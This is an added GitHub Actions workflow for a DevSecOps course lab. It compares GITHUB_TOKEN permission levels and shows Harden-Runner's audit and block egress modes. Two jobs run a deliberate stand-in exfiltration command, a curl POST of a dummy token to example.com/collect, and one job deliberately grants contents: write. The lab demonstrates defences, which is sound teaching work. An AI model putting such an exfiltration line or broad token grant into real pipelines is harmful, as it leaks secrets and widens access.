@@ -1,0 +1,125 @@
+name: lab-18-08-runner-side
+
+# Chapter 18.08, the two steps of the lab that only a real GitHub Actions run
+# can show. The rest of the lab (labs/18-08.sh) runs through lab-on-runner.yml.
+#
+#   token-none, token-read, token-write
+#       The same API call, made with the job's GITHUB_TOKEN under three
+#       permissions blocks. The call creates a branch ref at the commit that
+#       triggered the run. Only the write job is allowed to, and it deletes
+#       the ref in the next call.
+#   egress-audit, egress-block
+#       The same outbound request from a job with Harden-Runner in audit mode
+#       and from one in block mode. The request stands in for a step that sends
+#       a secret to a host the workflow never listed.
+#
+# It touches nothing outside this repository, and no job holds a secret. It runs
+# when this file changes on the lab branch, and by hand (workflow_dispatch) once
+# the file is on the default branch.
+
+on:
+  push:
+    branches: [devsecops/18-08]
+    paths: [.github/workflows/lab-18-08-runner-side.yml]
+  workflow_dispatch: {}
+
+permissions: {}
+
+jobs:
+  token-none:
+    runs-on: ubuntu-latest
+    permissions: {}
+    steps:
+      - name: Probe the token
+        env:
+          GITHUB_TOKEN: ${{ github.token }}
+          PROBE: token-none
+        run: |
+          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          echo '## runner side, step 1: permissions: {}'
+          run <<'CMD'
+          ref="refs/heads/lab-18-08-probe-$PROBE"
+          curl -sS -o body.json -D headers.txt -w 'POST git/refs: HTTP %{http_code}\n' -X POST -H "Authorization: Bearer $GITHUB_TOKEN" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs" -d "{\"ref\":\"$ref\",\"sha\":\"$GITHUB_SHA\"}"
+          jq -r .message body.json
+          grep -i '^x-accepted-github-permissions' headers.txt | tr -d '\r'
+          CMD
+
+  token-read:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    steps:
+      - name: Probe the token
+        env:
+          GITHUB_TOKEN: ${{ github.token }}
+          PROBE: token-read
+        run: |
+          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          echo '## runner side, step 2: permissions: contents: read'
+          run <<'CMD'
+          ref="refs/heads/lab-18-08-probe-$PROBE"
+          curl -sS -o body.json -D headers.txt -w 'POST git/refs: HTTP %{http_code}\n' -X POST -H "Authorization: Bearer $GITHUB_TOKEN" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs" -d "{\"ref\":\"$ref\",\"sha\":\"$GITHUB_SHA\"}"
+          jq -r .message body.json
+          grep -i '^x-accepted-github-permissions' headers.txt | tr -d '\r'
+          CMD
+
+  token-write:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+    steps:
+      - name: Probe the token
+        env:
+          GITHUB_TOKEN: ${{ github.token }}
+          PROBE: token-write
+        run: |
+          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          echo '## runner side, step 3: permissions: contents: write (deliberate: the grant this chapter argues against)'
+          run <<'CMD'
+          ref="refs/heads/lab-18-08-probe-$PROBE"
+          curl -sS -o body.json -D headers.txt -w 'POST git/refs: HTTP %{http_code}\n' -X POST -H "Authorization: Bearer $GITHUB_TOKEN" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs" -d "{\"ref\":\"$ref\",\"sha\":\"$GITHUB_SHA\"}"
+          jq -r '.ref' body.json
+          CMD
+          echo '## runner side, step 4: the same job removes the ref it made'
+          run <<'CMD'
+          curl -sS -o /dev/null -w 'DELETE git/refs: HTTP %{http_code}\n' -X DELETE -H "Authorization: Bearer $GITHUB_TOKEN" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/$GITHUB_REPOSITORY/git/refs/heads/lab-18-08-probe-$PROBE"
+          CMD
+
+  egress-audit:
+    runs-on: ubuntu-latest
+    permissions: {}
+    steps:
+      - uses: step-security/harden-runner@dc2769abcc0fcfbadfc1df54081c1608579ef6b2 # v2.22.2
+        with:
+          egress-policy: audit
+      - name: Send a request to a host the workflow never listed
+        run: |
+          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          echo '## runner side, step 5: Harden-Runner in audit mode (deliberate: a stand-in for exfiltration)'
+          run <<'CMD'
+          curl -sS --max-time 20 -o /dev/null -w 'example.com: HTTP %{http_code}\n' -X POST -d 'token=not-a-secret' https://example.com/collect; echo "curl exit=$?"
+          CMD
+
+  egress-block:
+    runs-on: ubuntu-latest
+    permissions: {}
+    steps:
+      - uses: step-security/harden-runner@dc2769abcc0fcfbadfc1df54081c1608579ef6b2 # v2.22.2
+        with:
+          egress-policy: block
+          allowed-endpoints: >
+            api.github.com:443
+      - name: Call an allowed endpoint
+        run: |
+          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          echo '## runner side, step 6: Harden-Runner in block mode, an endpoint on the list'
+          run <<'CMD'
+          curl -sS --max-time 20 -o /dev/null -w 'api.github.com: HTTP %{http_code}\n' https://api.github.com/zen; echo "curl exit=$?"
+          CMD
+      - name: Send a request to a host the workflow never listed
+        run: |
+          run() { local c; c=$(cat); printf '$ %s\n' "$c"; eval "$c" 2>&1; echo; }
+          echo '## runner side, step 7: the same request as step 5, now in block mode (deliberate)'
+          run <<'CMD'
+          curl -sS --max-time 20 -o /dev/null -w 'example.com: HTTP %{http_code}\n' -X POST -d 'token=not-a-secret' https://example.com/collect; echo "curl exit=$?"
+          CMD
